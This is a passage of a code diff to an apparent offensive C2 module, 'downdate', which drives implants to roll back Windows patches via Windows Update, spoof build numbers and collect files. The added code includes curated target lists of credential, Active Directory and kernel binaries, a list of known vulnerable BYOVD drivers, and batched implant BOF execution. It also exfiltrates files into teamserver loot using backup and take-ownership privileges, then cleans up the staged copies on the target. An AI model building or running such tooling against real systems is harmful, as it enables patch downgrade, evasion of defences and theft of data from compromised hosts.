@@ -26,6 +26,8 @@ import base64
 import http.client
 import json
 import os
+import re
+import shutil
 from struct import pack
 from urllib.parse import urlparse
 
@@ -66,7 +68,7 @@ def _make_packer():
 
 CMD_INFO, CMD_STAGE, CMD_ROLLBACK, CMD_COLLECT, CMD_SPOOF, CMD_LOCKDOWN, CMD_UNLOCK = 0, 1, 2, 3, 4, 5, 6
 F_REBOOT, F_DRYRUN, F_COHERENT, F_FORCE, F_NO_TI_START, F_RESTORE_VER, F_LK_SOFT, F_CLEAR_PENDING, F_LK_STOP = 1, 2, 4, 8, 16, 32, 64, 128, 256
-F_COL_FIND, F_COL_ALL = 512, 1024
+F_COL_FIND, F_COL_ALL, F_COL_CLEANSTAGE, F_COL_LIST = 512, 1024, 2048, 4096
 
 SYS32 = "C:\\Windows\\System32"
 
@@ -123,6 +125,87 @@ COLLECT_PRESETS = {
     "kernel": PRESETS["kernel"],
 }
 
+# Curated top-100 Windows-native binaries worth reverse-engineering / patch-diffing.
+# Grouped by research theme so operators can pull either all 100 (`--preset top100`)
+# or just one slice (e.g. `--preset top100-creds`). Bare filenames are intentional:
+# the BOF auto-resolves them across System32\drivers, System32 and WinSxS.
+TOP100_CATEGORIES = {
+    # 12 network/SMB/RPC/HTTP kernel drivers (LPE, remote surfaces, taint/crypto parsing)
+    "top100-net": [
+        "afd.sys", "tcpip.sys", "netio.sys", "netbt.sys", "http.sys", "srvnet.sys",
+        "srv2.sys", "mup.sys", "rdbss.sys", "nsiproxy.sys", "ndis.sys", "ws2ifsl.sys",
+    ],
+    # 12 filesystem, CLFS logging & kernel crypto/code-integrity binaries
+    "top100-fs": [
+        "clfs.sys", "ntfs.sys", "fastfat.sys", "exfat.sys", "refs.sys", "fltmgr.sys",
+        "partmgr.sys", "volsnap.sys", "cng.sys", "ksecdd.sys", "ksecpkg.sys", "ci.dll",
+    ],
+    # 10 GUI / window manager / DirectX kernel & HID input drivers
+    "top100-gui": [
+        "win32k.sys", "win32kbase.sys", "win32kfull.sys", "dxgkrnl.sys", "dxgmms2.sys",
+        "dxgmms1.sys", "condrv.sys", "kbdclass.sys", "mouclass.sys", "hidclass.sys",
+    ],
+    # 10 core kernel, Secure Kernel (VTL1), SkCI and Hyper-V hypervisor components
+    "top100-kernel-secure": [
+        "ntoskrnl.exe", "hal.dll", "ntdll.dll", "kdcom.dll", "securekernel.exe",
+        "skci.dll", "hvix64.exe", "hvloader.dll", "winload.efi", "winload.exe",
+    ],
+    # 14 LSASS / Kerberos / Netlogon / NTLM / credential & SSP binaries
+    "top100-creds": [
+        "lsass.exe", "lsasrv.dll", "kerberos.dll", "kdcsvc.dll", "kdcpw.dll", "cryptdll.dll",
+        "netlogon.dll", "samsrv.dll", "samlib.dll", "wdigest.dll", "msv1_0.dll", "tspkg.dll",
+        "credssp.dll", "vaultcli.dll",
+    ],
+    # 6 Active Directory Domain Services / LDAP / directory database modules
+    "top100-ad": [
+        "ntdsai.dll", "ntdsa.dll", "wldap32.dll", "ntdsapi.dll", "dsparse.dll", "esent.dll",
+    ],
+    # 12 AD CS (certificate services) & crypto API modules
+    "top100-adcs": [
+        "certsrv.exe", "certca.dll", "certcli.dll", "certdb.dll", "certenc.dll", "certutil.exe",
+        "certpdef.dll", "certxds.dll", "crypt32.dll", "cryptsp.dll", "bcrypt.dll", "ncrypt.dll",
+    ],
+    # 14 service manager, RPC/COM, print spooler & RDP/session modules
+    "top100-services": [
+        "services.exe", "rpcrt4.dll", "rpcss.dll", "ole32.dll", "combase.dll", "spoolsv.exe",
+        "spoolss.dll", "win32spl.dll", "localspl.dll", "termsrv.dll", "mstscax.dll", "winsta.dll",
+        "wtsapi32.dll", "userenv.dll",
+    ],
+    # 8 Windows Update / installer / servicing executables & libraries (incl. dpx.dll TrustedDpx)
+    "top100-update": [
+        "wuaueng.dll", "wuapi.dll", "WaaSMedicSvc.dll", "usoapi.dll",
+        "dpx.dll", "msiexec.exe", "msi.dll", "poqexec.exe",
+    ],
+    # 2 storage bus/NVMe drivers -> total across categories: 12+12+10+10+14+6+12+14+8+2 = 100
+    "top100-storage": ["storport.sys", "stornvme.sys"],
+}
+
+# Flatten all categories in declared order, deduplicated by lowercased filename.
+_TOP100_FLAT = []
+_seen_top100 = set()
+for _cat_files in TOP100_CATEGORIES.values():
+    for _fn in _cat_files:
+        if _fn.lower() not in _seen_top100:
+            _seen_top100.add(_fn.lower())
+            _TOP100_FLAT.append(_fn)
+
+# Invariant check: top100 must literally contain 100 distinct files (fail loudly on edit mistakes).
+assert len(_TOP100_FLAT) == 100, "top100 preset must contain exactly 100 distinct files (got %d)" % len(_TOP100_FLAT)
+
+COLLECT_PRESETS["top100"] = list(_TOP100_FLAT)
+for _pname, _flist in TOP100_CATEGORIES.items():
+    COLLECT_PRESETS[_pname] = list(_flist)
+# 'storage' slice is tiny so it is listed in presets but not asserted separately.
+
+# Classic vulnerable third-party BYOVD driver filenames commonly present on hosts with vendor tools
+# (missing ones are reported and skipped cleanly by the BOF, never fatal to a batch).
+COLLECT_PRESETS["byovd"] = [
+    "dbutil_2_3.sys", "dbutil.sys", "rtcore64.sys", "rtcore32.sys", "gdrv.sys", "gdrv2.sys",
+    "asmmap64.sys", "asmmap.sys", "iqvw64e.sys", "iqvw32e.sys", "winring0x64.sys", "winring0.sys",
+    "winring0_1_2_0.sys", "msio64.sys", "msio32.sys", "asupio64.sys", "cpuz143_x64.sys", "cpuz_x64.sys",
+    "tvicport.sys", "speedfan.sys", "ene.sys", "glckio2.sys", "evga.sys",
+]
+
 HELP_TEXT = r"""downdate — Windows component downgrade via Windows Update (Pending.xml + poqexec), build spoof & driver collector
 
 Usage:
@@ -131,12 +214,32 @@ Usage:
   downdate stage (--preset NAME | --file DST [--src SRC] | --pair SRC=DST) [flags]
   downdate rollback [--backup-dir DIR] [--reboot] [--reboot-timeout SEC] --confirm
   downdate collect (--preset PNAME | --file SPEC [--file SPEC...] | --find PATTERN) [flags]
-    SPEC can be a full path OR a bare filename (auto-resolved in drivers/System32/WinSxS/DriverStore).
-    --all          collect ALL distinct versions of each named file from WinSxS + DriverStore (diffing)
-    --find PAT     find .sys files matching PAT in System32\drivers and Program Files (1st/2nd levels, EDR drivers)
-    --outdir DIR   target staging dir | --no-download: leave on target without auto-pull into loot
-    Collector uses SeBackupPrivilege + FILE_FLAG_BACKUP_SEMANTICS + full share flags to read ACL/handle-protected
-    files and computes SHA-256 in-stream; wrapper downloads files to teamserver loot and verifies SHA-256.
+    SPEC: full path OR bare filename (auto-resolved in System32\drivers, System32, WinSxS/DriverStore).
+    Selection (combinable / repeatable):
+      --preset NAME     collect preset (repeatable). Run `downdate presets` to see all names.
+      --file SPEC       explicit file path or bare name (repeatable)
+      --find PAT        find .sys matching PAT in System32\drivers and Program Files (EDR drivers etc.)
+      --all             collect ALL distinct versions from WinSxS + DriverStore (version-suffixed names)
+    Modes & batching:
+      --list / --dry-run   PLAN ONLY: list resolved candidates, sizes and versions; 0 bytes written on target
+      --batch-size N       files per BOF batch 1..64 (default 32) — supports top100 & large lists in chunks
+      --bof-wait SEC       per-batch BOF timeout (default 120, 180 with --all/--find)
+      --non-threaded       (default ON) standard non-threaded BOF on implant C2 thread — safest for batches
+      --threaded           opt-in BOF worker thread (batches are still strictly serialized by wait-until-done)
+    Filters (applied before download; filtered staging still cleaned up):
+      --include SUBSTR     keep only paths containing SUBSTR (repeatable, case-insensitive)
+      --exclude SUBSTR     drop paths containing SUBSTR (repeatable, case-insensitive)
+      --only-ext .sys,.dll keep only given extensions (comma-separated)
+      --max-size MB        skip downloading files larger than MB
+    Download, library & cleanup:
+      --outdir DIR      base staging dir on target (default C:\Users\Public\downdate-collect)
+      --no-download     leave files staged on target (no auto-download, no staging cleanup)
+      --keep-staging    download but leave staged copies on target (default: clean staged copies after verified download)
+      --lib DIR         also copy verified files into local Kali library DIR + write MANIFEST.sha256 (sha256sum -c ready)
+      --skip-existing   skip download when an identical verified SHA-256 is already in --lib (default lib: ~/downdate-library)
+      --dl-timeout SEC  per-file MOP download task timeout (default 240; large C2 chunk transfers need patience)
+    Security/proof: SeBackupPrivilege + SeRestorePrivilege + SeTakeOwnershipPrivilege + full share flags;
+    SHA-256 computed in C in-stream on target, re-verified on loot on Kali, indexed in downdate_reverse_index.json.
   downdate spoof --build NUM --ubr NUM [--dry-run] --confirm
   downdate spoof --restore --confirm
   downdate lockdown [--soft] [--stop-services] [--dry-run] --confirm
@@ -162,7 +265,8 @@ Flags for stage:
   --reboot-timeout S  seconds before reboot when --reboot given (default 5)
   --confirm           required for real stage/rollback/spoof
 
-collect presets: lpe-drivers (afd, clfs, ntfs, http, tcpip, win32k, win32kfull, dxgkrnl), afd, clfs, core, kernel
+collect presets: top100 (100 curated files), top100-net/fs/gui/kernel-secure/creds/ad/adcs/services/update/storage,
+  byovd (classic vulnerable third-party .sys names), lpe-drivers, afd, clfs, core, kernel
   In MOP, collect automatically downloads staged copies to teamserver loot via native `download`.
   Files are copied with sharing flags (SeBackup not required for readable system drivers/DLLs; works as admin/SYSTEM).
 
@@ -258,6 +362,41 @@ def _mop_http_task(demonID, cmd, args, line, wait=60):
         return False, {}
 
 
+def _mop_http_get(path, timeout_s=30):
+    """GET a Maelstrom MOP HTTP JSON endpoint using token from mop.token file (token never printed).
+
+    Used for polling GET /v1/tasks/<task_id>?wait=... until a BOF batch reaches state == 'done'
+    before the wrapper queues the next batch on the same target.
+    """
+    base = os.environ.get("MAELSTROM_MOP_URL") or "http://127.0.0.1:40157"
+    if "://" not in base:
+        base = "http://" + base
+    u = urlparse(base)
+    host = u.hostname or "127.0.0.1"
+    port = u.port or 40157
+    headers = {}
+    tok = _mop_token()
+    if tok:
+        headers["Authorization"] = "Bearer " + tok
+    try:
+        if u.scheme == "https":
+            conn = http.client.HTTPSConnection(host, port, timeout=int(timeout_s))
+        else:
+            conn = http.client.HTTPConnection(host, port, timeout=int(timeout_s))
+        conn.request("GET", path, headers=headers)
+        res = conn.getresponse()
+        raw = res.read().decode("utf-8", "replace")
+        conn.close()
+        if 200 <= res.status < 300:
+            try:
+                return json.loads(raw)
+            except Exception:
+                return None
+        return None
+    except Exception:
+        return None
+
+
 def _extract_output_text(obj, depth=0):
     if depth > 5 or obj is None:
         return ""
@@ -335,12 +474,54 @@ def _parse_kv(demon, param, spec_bool, spec_val):
     return cfg
 
 
-def _run_bof(demon, label, cmd_id, flags, timeout, backup_dir, out_dir, pairs, sbuild="", ubr=0, wait=120):
+# Terminal states of a Maelstrom task we know from MOP /v1/tasks responses. Anything else
+# (notably "sent" / "queued") means the task may STILL be executing on the target.
+_TASK_NONTERMINAL = ("sent", "queued", "pending", "running", "dispatched")
+
+
+def _wait_task_done(res, max_extra_wait_s=180):
+    """Ensure an InlineExecute task JSON has reached terminal state before next BOF is queued.
+
+    CoffeeLdr keeps process-global output buffers. If wrapper fires batch 2 while batch 1's BOF
+    is still finishing output/cleanup on target, concurrent BOFs corrupt shared state (observed
+    as 0xc0000005 crash in Demon process on Windows Server 2025). So we long-poll
+    GET /v1/tasks/<id>?wait=... until state is no longer non-terminal.
+    Returns the last seen task dict (may still be non-terminal if deadline exhausted).
+    """
+    if not isinstance(res, dict):
+        return res
+    deadline = time.time() + max(0, int(max_extra_wait_s))
+    cur = res
+    while isinstance(cur, dict) and str(cur.get("state", "sent")) in _TASK_NONTERMINAL:
+        tid = cur.get("task_id")
+        remaining = deadline - time.time()
+        if not tid or remaining <= 0:
+            break
+        step = int(min(15, max(1, remaining)))
+        got = _mop_http_get("/v1/tasks/%s?wait=%d" % (tid, step), timeout_s=step + 20)
+        if isinstance(got, dict):
+            cur = got
+        else:
+            time.sleep(2)
+    return cur
+
+
+def _run_bof(demon, label, cmd_id, flags, timeout, backup_dir, out_dir, pairs, sbuild="", ubr=0, wait=120, threaded=False):
+    """Pack and execute downdate BOF through Maelstrom InlineExecute and WAIT for task completion.
+
+    `threaded=False` (default) uses Maelstrom's standard non-threaded BOF execution on the
+    implant C2 thread — safe and non-overlapping. `threaded=True` is opt-in only; even then
+    `_wait_task_done` blocks until task state reaches 'done' so batches never overlap.
+    `CTX["wait"]` is set for this call and always restored afterwards.
+    """
     obj = os.path.join(_kit_dir(), "ObjectFiles", "downdate.x64.o")
     if not os.path.isfile(obj):
         demon.ConsoleWrite(demon.CONSOLE_ERROR, "missing BOF %s — run make -C modules/downdate" % obj)
         return False
 
+    # Wire format matches BeaconDataParse order in downdate.c:
+    #   cmd, flags, timeout (ints), bdir, odir (strings), count (int), sbuild (string), ubr (int),
+    #   then `count` (src, dst) string pairs, whole block prefixed with <L total byte length.
     pk = _make_packer()
     pk.addint(cmd_id)
     pk.addint(flags)
@@ -354,23 +535,24 @@ def _run_bof(demon, label, cmd_id, flags, timeout, backup_dir, out_dir, pairs, s
         pk.addstr(src)
         pk.addstr(dst)
 
-    # GUI Packer compatibility check (real GUI Packer uses addstr/addint like ours)
     buf = pk.getbuffer()
 
     CTX["script_line"] = label
     CTX["task_line"] = label
     CTX["error"] = ""
-    # In MOP _inline reads CTX["wait"] and blocks for output; default to generous window for WinSxS scans
     prev_wait = _ctx_get("wait")
-    if prev_wait is None or (isinstance(prev_wait, int) and prev_wait < 45):
-        CTX["wait"] = wait
-    TaskID = demon.ConsoleWrite(demon.CONSOLE_TASK, label)
-    ok = demon.InlineExecute(TaskID, "go", obj, buf, False)
-    if prev_wait is None:
+    try:
+        CTX["wait"] = int(wait)
+        TaskID = demon.ConsoleWrite(demon.CONSOLE_TASK, label)
+        demon.InlineExecute(TaskID, "go", obj, buf, bool(threaded))
+    finally:
         CTX["wait"] = prev_wait
-    if ok is False and _ctx_get("error"):
-        return False
-    return _ctx_get("last") if _ctx_get("last") is not None else TaskID
+
+    res = _ctx_get("last")
+    if res is None and not CTX.get("error"):
+        return TaskID
+    # Block until target task actually finishes (prevents overlapping BOFs in batch mode).
+    return _wait_task_done(res, max_extra_wait_s=max(int(wait), 120))
 
 
 def dd_info(demonID, *param):
@@ -382,13 +564,30 @@ def dd_info(demonID, *param):
 
 
 def dd_presets(demonID, *param):
+    """List stage/collect presets concisely, or print full contents of a single named preset."""
     demon = Demon(demonID)
+    want = str(param[0]).strip() if param else ""
+    if want:
+        for table_name, table in (("stage", PRESETS), ("collect", COLLECT_PRESETS)):
+            if want in table:
+                flist = table[want]
+                body = "\n".join("  %3d. %s" % (i + 1, x) for i, x in enumerate(flist))
+                demon.ConsoleWrite(demon.CONSOLE_INFO, "%s preset '%s' (%d files):\n%s" % (table_name, want, len(flist), body))
+                return True
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "Unknown preset '%s' — run `downdate presets` for names." % want)
+        return False
+
     lines = ["downdate stage presets (src defaults to auto = oldest WinSxS revision):"]
     for k, v in sorted(PRESETS.items()):
-        lines.append("  %-13s %s" % (k, ", ".join(os.path.basename(p) for p in v)))
-    lines.append("downdate collect presets:")
+        lines.append("  %-18s (%d files) %s" % (k, len(v), ", ".join(os.path.basename(p) for p in v[:8])))
+    lines.append("downdate collect presets (run `downdate presets <name>` to list every file):")
     for k, v in sorted(COLLECT_PRESETS.items()):
-        lines.append("  %-13s %s" % (k, ", ".join(os.path.basename(p) for p in v)))
+        if len(v) <= 10:
+            preview = ", ".join(os.path.basename(p) for p in v)
+        else:
+            preview = ", ".join(os.path.basename(p) for p in v[:8]) + ", ... (+%d more)" % (len(v) - 8)
+        lines.append("  %-22s (%d files) %s" % (k, len(v), preview))
+    lines.append("Tip: presets can be repeated on collect: downdate collect --preset top100-adcs --preset top100-creds")
     demon.ConsoleWrite(demon.CONSOLE_INFO, "\n".join(lines))
     return True
 
@@ -592,107 +791,493 @@ def _verify_downloaded_loot(basename, want_sha, timeout_s=12):
     return None, "download not completed/verified in time"
 
 
-def dd_collect(demonID, *param):
-    """Reverse-engineering collector for arbitrary .sys (incl. EDR drivers) and components.
+# ---------------------------------------------------------------------------
+# Reverse-engineering library helpers (pure Python on the operator side).
+# They only run on Kali (never on the target) and never modify system loot files —
+# they copy verified loot into an optional clean `--lib` directory and maintain a
+# `MANIFEST.sha256` (verifiable with `sha256sum -c`) plus a `.hash_index.json` cache
+# that maps SHA-256 -> library filenames for fast `--skip-existing` lookups.
+# ---------------------------------------------------------------------------
 
-    Supports short file names (auto-resolved in System32/drivers, System32, WinSxS, DriverStore),
-    full paths, --all versions from WinSxS/DriverStore, --find PATTERN for .sys across drivers +
-    Program Files, and optional SHA-256 verified automatic download into teamserver loot.
+def _lib_index_path(lib_dir):
+    return os.path.join(lib_dir, ".hash_index.json")
+
+
+def _lib_read_index(lib_dir):
+    p = _lib_index_path(lib_dir)
+    try:
+        if os.path.isfile(p):
+            d = json.loads(open(p, encoding="utf-8").read() or "{}")
+            if isinstance(d, dict):
+                return d
+    except Exception:
+        pass
+    return {}
+
+
+def _lib_write_manifest(lib_dir, index):
+    """Rebuild MANIFEST.sha256 from index entries that still exist and hash-match."""
+    lines = []
+    for sha in sorted(index.keys()):
+        rels = index.get(sha) or []
+        for rel in sorted(set(rels)):
+            fp = os.path.join(lib_dir, rel)
+            if os.path.isfile(fp) and _local_sha256(fp) == sha.lower():
+                lines.append("%s  %s" % (sha.lower(), rel.replace(os.sep, "/")))
+    tmp = os.path.join(lib_dir, "MANIFEST.sha256.tmp")
+    with open(tmp, "w", encoding="utf-8") as fh:
+        fh.write("\n".join(lines) + ("\n" if lines else ""))
+    os.replace(tmp, os.path.join(lib_dir, "MANIFEST.sha256"))
+
+
+def _lib_lookup_hash(lib_dir, want_sha):
+    """Find an existing library file with exact verified SHA-256 (checks real file hash)."""
+    if not lib_dir or not want_sha:
+        return None
+    want = want_sha.lower()
+    idx = _lib_read_index(lib_dir)
+    # Fast path: index lists known relative filenames for this hash.
+    candidates = list(idx.get(want) or [])
+    # Fallback: scan flat lib files if index was not written yet.
+    if not candidates and os.path.isdir(lib_dir):
+        try:
+            candidates = [fn for fn in os.listdir(lib_dir)
+                          if os.path.isfile(os.path.join(lib_dir, fn)) and not fn.startswith(".") and fn != "MANIFEST.sha256"]
+        except OSError:
+            candidates = []
+    for rel in candidates:
+        fp = os.path.join(lib_dir, rel)
+        try:
+            if os.path.isfile(fp) and _local_sha256(fp) == want:
+                return rel
+        except OSError:
+            continue
+    return None
+
+
+def _lib_store_file(lib_dir, src_loot_path, sha256, base_name):
+    """Copy verified loot into lib dir with collision-safe naming and update MANIFEST.sha256 + index."""
+    if not lib_dir or not src_loot_path or not os.path.isfile(src_loot_path):
+        return ""
+    os.makedirs(lib_dir, exist_ok=True)
+    sha = sha256.lower()
+    # Sanitize basename to a single safe filename component.
+    safe = os.path.basename(base_name.replace("/", "\\")) or ("file_" + sha[:12])
+    rel = safe
+    dst = os.path.join(lib_dir, rel)
+    if os.path.isfile(dst):
+        existing_sha = _local_sha256(dst)
+        if existing_sha != sha:
+            stem, ext = os.path.splitext(safe)
+            rel = "%s_%s%s" % (stem, sha[:10], ext)
+            dst = os.path.join(lib_dir, rel)
+    if not os.path.isfile(dst) or _local_sha256(dst) != sha:
+        shutil.copy2(src_loot_path, dst)
+    # Double-check copy integrity before registering in manifest.
+    if _local_sha256(dst) != sha:
+        return ""
+    idx = _lib_read_index(lib_dir)
+    lst = list(idx.get(sha) or [])
+    if rel not in lst:
+        lst.append(rel)
+        idx[sha] = lst
+    tmp_idx = _lib_index_path(lib_dir) + ".tmp"
+    with open(tmp_idx, "w", encoding="utf-8") as fh:
+        json.dump(idx, fh, indent=2)
+    os.replace(tmp_idx, _lib_index_path(lib_dir))
+    _lib_write_manifest(lib_dir, idx)
+    return dst
+
+
+def _clean_staging_batch(demon, batch_outdir, staged_outpaths, threaded):
+    """Run BOF F_COL_CLEANSTAGE to delete staged copies of downloaded files from one batch dir.
+
+    Safe by construction: the BOF refuses any path under C:\\Windows and only deletes
+    the basenames we pass inside batch_outdir (plus its own manifest.tsv).
+    """
+    if not staged_outpaths:
+        return False
+    pairs = [["auto", p] for p in staged_outpaths[:64]]
+    res = _run_bof(demon, "downdate collect --clean-staging", CMD_COLLECT, F_COL_CLEANSTAGE,
+                   5, "", batch_outdir, pairs, wait=60, threaded=threaded)
+    txt = _extract_output_text(res) if res else ""
+    return "Cleaned staging" in txt or "Cleaned staging" in txt.replace("\r", "")
+
+
+# Regex patterns anchored on tab-delimited numeric/version and 64-hex SHA-256 fields so records
+# still parse cleanly even if CoffeeLdr output chunks split or concatenate line boundaries.
+_COLLECTED_RE = re.compile(r"COLLECTED\t([^\t\r\n]+)\t([^\t\r\n]+)\t(\d+)\t([^\t\r\n]+)\t([0-9a-fA-F]{64})")
+_CANDIDATE_RE = re.compile(r"CANDIDATE\t([^\t\r\n]+)\t(\d+)\t([^\t\r\n]+)")
+
+
+def _concat_bof_outputs(res):
+    """Concatenate raw `Output` text from MOP task outputs in order (without JSON noise)."""
+    parts = []
+    def walk(o):
+        if isinstance(o, dict):
+            if isinstance(o.get("Output"), str) and o.get("Output"):
+                parts.append(o["Output"])
+            for v in o.values():
+                if isinstance(v, (dict, list)):
+                    walk(v)
+        elif isinstance(o, list):
+            for it in o:
+                walk(it)
+    walk(res)
+    return "".join(parts)
+
+
+def dd_collect(demonID, *param):
+    """Advanced binary collector for reverse engineering, diffing and BYOVD research.
+
+    Supports presets (including `top100` = 100 curated files, category presets, `byovd`),
+    bare filenames, full paths, all WinSxS versions, EDR `.sys` `--find`, plan-only `--list`,
+    chunked downloads with isolated per-batch staging cleanup, operator `--lib` library with
+    MANIFEST.sha256 and `--skip-existing` hash dedup, plus client-side filters.
     """
     demon = Demon(demonID)
     if not _is_x64(demon):
         demon.ConsoleWrite(demon.CONSOLE_ERROR, "downdate is x64 only")
         return False
+
     items = [str(a) for a in param]
-    sb = {"--no-download": "nodl", "--all": "all", "--confirm": "confirm"}
-    sv = {"--preset": "preset", "--outdir": "outdir", "--find": "find"}
-    files = []
-    cleaned = []
+    # Manual scan for multi-value flags (--preset, --file, --find, --include, --exclude).
+    presets_req, files, find_pats, includes, excludes = [], [], [], [], []
+    sb = {
+        "--no-download": "nodl", "--all": "all", "--confirm": "confirm",
+        "--list": "list", "--dry-run": "list", "--clean-staging": "clean",
+        "--keep-staging": "keepstage", "--skip-existing": "skipexist",
+        "--threaded": "thr", "--non-threaded": "nothr",
+    }
+    sv = {
+        "--outdir": "outdir", "--batch-size": "bsize", "--max-size": "maxmb",
+        "--lib": "lib", "--only-ext": "onlyext", "--dl-timeout": "dltimeout", "--bof-wait": "bofwait",
+    }
+    rest = []
     i = 0
     while i < len(items):
-        if items[i] == "--file":
+        tok = items[i]
+        if tok == "--preset":
             if i + 1 >= len(items):
-                demon.ConsoleWrite(demon.CONSOLE_ERROR, "--file requires path or filename")
+                demon.ConsoleWrite(demon.CONSOLE_INFO, "downdate: --preset requires a name")
+                return False
+            presets_req.append(items[i + 1]); i += 2; continue
+        if tok == "--file":
+            if i + 1 >= len(items):
+                demon.ConsoleWrite(demon.CONSOLE_INFO, "downdate: --file requires a path or filename")
                 return False
             files.append(items[i + 1]); i += 2; continue
-        cleaned.append(items[i]); i += 1
-    cfg = _parse_kv(demon, cleaned, sb, sv)
+        if tok == "--find":
+            if i + 1 >= len(items):
+                demon.ConsoleWrite(demon.CONSOLE_INFO, "downdate: --find requires a pattern")
+                return False
+            find_pats.append(items[i + 1]); i += 2; continue
+        if tok in ("--include", "--exclude"):
+            if i + 1 >= len(items):
+                demon.ConsoleWrite(demon.CONSOLE_INFO, "%s requires a substring" % tok)
+                return False
+            if tok == "--include":
+                includes.append(items[i + 1].lower())
+            else:
+                excludes.append(items[i + 1].lower())
+            i += 2; continue
+        rest.append(tok)
+        i += 1
+
+    cfg = _parse_kv(demon, rest, sb, sv)
     if cfg is None:
         return False
-    cfg["_files"] = files
 
-    find_pat = cfg.get("find") or ""
-    pairs = []
-    if find_pat:
-        # C expands matching .sys files from drivers/Program Files; optional extra explicit files appended
-        for f in files:
-            pairs.append(["auto", f])
-    else:
-        pairs = _parse_pairs(demon, cfg, COLLECT_PRESETS)
-        if not pairs:
-            return False
-    pairs = pairs[:64]
-    bof_pairs = [["auto", dst] for _, dst in pairs]
+    all_flag = bool(cfg.get("all"))
+    list_flag = bool(cfg.get("list"))
+    nodl = bool(cfg.get("nodl"))
+    # Staging cleanup runs AFTER verified downloads (never when leaving files on target or skipping download).
+    clean_staging = not nodl and not list_flag and not cfg.get("keepstage")
+    # Default NON-THREADED for collector: CoffeeLdr uses shared global output state, so sequential
+    # non-threaded BOF tasks are the safest model. `--threaded` is an explicit opt-in (and even then
+    # _wait_task_done serializes batches so two BOFs never run concurrently on the target).
+    threaded = bool(cfg.get("thr")) and not cfg.get("nothr")
 
-    flags = (F_COL_FIND if find_pat else 0) | (F_COL_ALL if cfg.get("all") else 0)
-    outdir = cfg.get("outdir") or ""
+    try:
+        batch_size = int(cfg.get("bsize") or 32)
+    except ValueError:
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "--batch-size must be an integer 1..64 (BOF per-run buffer cap is 64)")
+        return False
+    if batch_size < 1 or batch_size > 64:
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "--batch-size must be 1..64 (single BOF run holds up to 64 resolved files)")
+        return False
 
-    if _ctx_get("wait") is None:
-        CTX["wait"] = 120
-    label = "downdate collect" + (" --find " + find_pat if find_pat else "") + (" --all" if cfg.get("all") else "")
-    res = _run_bof(demon, label, CMD_COLLECT, flags, 5, "", outdir, bof_pairs,
-                   sbuild=find_pat, wait=150)
-
-    if cfg.get("nodl"):
-        return res
-
-    out_text = _extract_output_text(res) if isinstance(res, (dict, list)) else ""
-    records = []
-    manual = []
-    for line in out_text.splitlines():
-        if line.startswith("COLLECTED\t"):
-            cols = line.rstrip("\r\n").split("\t")
-            if len(cols) >= 6:
-                outpath, srcpath, sz, ver, sha = cols[1], cols[2], cols[3], cols[4], cols[5]
-            elif len(cols) >= 2:
-                outpath, srcpath, sz, ver, sha = cols[1], cols[1], "0", "", ""
-            else:
-                continue
-            base = outpath.replace("/", "\\").split("\\")[-1]
-            ok, _data = _mop_http_task(demon.DemonID, "download", {"path": outpath}, "download " + outpath, wait=90)
-            if not ok:
-                manual.append(outpath)
-                continue
-            local_p, status = _verify_downloaded_loot(base, sha, timeout_s=8) if sha else (None, "downloaded")
-            records.append({"staging": outpath, "source": srcpath, "bytes": int(sz or 0), "version": ver,
-                            "sha256": sha, "loot_path": local_p or "", "status": status})
-
-    if records:
-        ok_cnt = sum(1 for r in records if r.get("loot_path"))
-        summary_lines = ["[+] downdate collect exfil: %d/%d file(s) downloaded and SHA-256 verified in teamserver loot." % (ok_cnt, len(records))]
-        for r in records:
-            summary_lines.append("  %s | ver=%s | %s B | sha256=%s -> %s" % (
-                r["source"].split("\\")[-1], r.get("version", ""), r["bytes"], r["sha256"][:16] + "...", r["loot_path"] or r["status"]))
-        demon.ConsoleWrite(demon.CONSOLE_INFO, "\n".join(summary_lines))
-        # Append to local reverse index JSON for offline research
+    max_mb = None
+    if cfg.get("maxmb") is not None:
         try:
-            idx_p = os.path.expanduser("~/github/maelstrom/data/loot/files/downdate_reverse_index.json")
+            max_mb = float(cfg.get("maxmb"))
+            if max_mb <= 0:
+                raise ValueError
+        except ValueError:
+            demon.ConsoleWrite(demon.CONSOLE_INFO, "--max-size must be a positive number of MB")
+            return False
+
+    try:
+        dl_timeout = int(cfg.get("dltimeout") or 240)
+        bof_wait = int(cfg.get("bofwait") or (180 if (all_flag or find_pats) else 120))
+    except ValueError:
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "--dl-timeout and --bof-wait must be integers")
+        return False
+
+    only_exts = None
+    if cfg.get("onlyext"):
+        only_exts = set()
+        for part in str(cfg.get("onlyext")).split(","):
+            part = part.strip().lower()
+            if part:
+                if not part.startswith("."):
+                    part = "." + part
+                only_exts.add(part)
+
+    lib_dir = os.path.expanduser(cfg.get("lib") or "").strip() if cfg.get("lib") else ""
+    if cfg.get("skipexist") and not lib_dir:
+        # Sensible default library when operator asks for dedup without naming a dir.
+        lib_dir = os.path.expanduser("~/downdate-library")
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "downdate: --skip-existing without --lib -> using default library %s" % lib_dir)
+    if lib_dir:
+        try:
+            os.makedirs(lib_dir, exist_ok=True)
+        except OSError as e:
+            demon.ConsoleWrite(demon.CONSOLE_INFO, "downdate: cannot create --lib dir %s (%s)" % (lib_dir, e))
+            return False
+
+    # Validate requested presets and build explicit spec list (deduplicated case-insensitively).
+    explicit_specs = []
+    for pname in presets_req:
+        if pname not in COLLECT_PRESETS:
+            demon.ConsoleWrite(demon.CONSOLE_INFO, "Unknown collect preset '%s' — run `downdate presets` for valid names." % pname)
+            return False
+        for dst in COLLECT_PRESETS[pname]:
+            explicit_specs.append(dst)
+    for f in files:
+        explicit_specs.append(f)
+
+    seen_spec = set()
+    dedup_specs = []
+    for s in explicit_specs:
+        key = s.strip().lower()
+        if key and key not in seen_spec:
+            seen_spec.add(key)
+            dedup_specs.append(s.strip())
+
+    if not dedup_specs and not find_pats:
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "Specify at least one --preset NAME, --file SPEC or --find PATTERN (e.g. --preset top100).")
+        return False
+
+    base_outdir = cfg.get("outdir") or "C:\\Users\\Public\\downdate-collect"
+    base_outdir = base_outdir.rstrip("\\")
+
+    # Build job queue. Find jobs run one BOF scan per pattern (C resolves up to 64 hits per pattern);
+    # explicit specs are chunked into batches of `batch_size` so staging on target stays small.
+    jobs = []
+    # Find jobs run standalone per pattern (never mix explicit specs into a find scan so neither
+    # side hits the BOF's 64-resolved-files per-run cap); explicit specs run in their own batches after.
+    if find_pats:
